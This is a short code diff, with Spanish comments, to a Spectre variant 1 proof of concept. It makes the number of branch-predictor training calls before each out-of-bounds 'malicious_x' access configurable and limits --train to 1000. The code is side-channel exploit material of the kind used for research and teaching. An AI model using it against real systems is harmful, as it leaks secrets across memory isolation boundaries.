@@ -47,21 +47,22 @@ static e2_result read_memory_byte(size_t malicious_x, int attempts, int train,
 
         int training_x = attempt % ARRAY1_SIZE;
 
-        /* Secuencia del PoC original: 5 entrenamientos y 1 ataque, repetido
-         * 5 veces. Cada llamada va precedida de un fallo de caché en
-         * array1_size para alargar la ventana especulativa. */
-        for (int j = 29; j >= 0; j--) {
+        /* Secuencia del PoC original: train entrenamientos y 1 ataque,
+         * repetido 5 veces. Con train=5 equivale a j=29..0 y j%6==0. Cada
+         * llamada va precedida de un fallo de caché en array1_size para
+         * alargar la ventana especulativa. */
+        const int stride = train + 1;
+        for (int j = 5 * stride - 1; j >= 0; j--) {
             flush_array1_size();
             for (volatile int z = 0; z < 100; z++) {
             }
             /* Misma selección sin saltos que el PoC original: evita que
              * las ramas del bucle alteren el predictor. */
-            size_t x = ((j % 6) - 1) & ~(size_t)0xFFFF;
+            size_t x = (((size_t)(j % stride)) - 1) & ~(size_t)0xFFFF;
             x = x | (x >> 16);
             x = (size_t)training_x ^ (x & (malicious_x ^ (size_t)training_x));
             victim_function(x);
         }
-        (void)train;
 
         for (int i = 0; i < 256; i++) {
             int mix_i = ((i * 167) + 13) & 255;
@@ -155,7 +156,7 @@ int main(int argc, char **argv) {
         return 2;
     }
     if (attempts == 0 || attempts > INT_MAX || train == 0 ||
-        train > INT_MAX || runs == 0 || runs > INT_MAX) {
+        train > 1000 || runs == 0 || runs > INT_MAX) {
         fprintf(stderr,
                 "error: --attempts, --train y --runs deben ser > 0 y caber "
                 "en int\n");
